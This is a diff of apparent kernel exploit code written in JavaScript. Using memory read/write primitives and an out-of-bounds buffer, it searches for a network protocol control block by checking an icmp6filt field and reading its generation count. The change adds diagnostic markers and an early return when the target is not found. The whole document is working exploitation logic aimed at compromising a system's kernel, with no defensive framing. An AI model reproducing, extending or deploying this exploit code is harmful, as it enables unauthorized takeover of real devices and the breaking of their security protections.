@@ -1250,7 +1250,7 @@
     }
     uwrite64(_marker_surface + 0x3F60n, 0x4641433100000000n); // "FAC1" — after read
     let search_start_idx = 0n;
-    let target_found = false;
+    let target_found = 0n;
     let pcb_start_offset = 0n;
     let icmp6filt_offset = 0x148n;
     let found = 0n;
@@ -1261,7 +1261,7 @@
       if (found != 0n) {
         pcb_start_offset = found - read_buffer & 0xFFFFFFFFFFFFFC00n;
         if (uread64(read_buffer + pcb_start_offset + icmp6filt_offset + 0x8n) == 0x0000ffffffffffffn) {
-          target_found = true;
+          target_found = 1n;
           uwrite64(_marker_surface + 0x3F10n, 0x544f550000000000n); // "TOU\0\0\0\0"
           break;
         }
@@ -1269,7 +1269,12 @@
       search_start_idx += 0x400n;
     } while (found != 0n && search_start_idx < oob_size);
     uwrite64(_marker_surface + 0x3F60n, 0x4641433300000000n); // "FAC3" — after memmem loop
-    if (target_found) {
+    uwrite64(_marker_surface + 0x3F68n, target_found); // diag: target_found
+    if (target_found == 0n) {
+      uwrite64(_marker_surface + 0x3F60n, 0x464e4f5400000000n); // "FNOT" — not found
+      return -1n;
+    }
+    uwrite64(_marker_surface + 0x3F60n, 0x464f554e00000000n); // "FOUN" — found
       LOG("[+] pcb_start_offset: " + pcb_start_offset.hex());
       let target_inp_gencnt = uread64(read_buffer + pcb_start_offset + 0x78n);
       LOG("[+] target_inp_gencnt: " + target_inp_gencnt.hex());
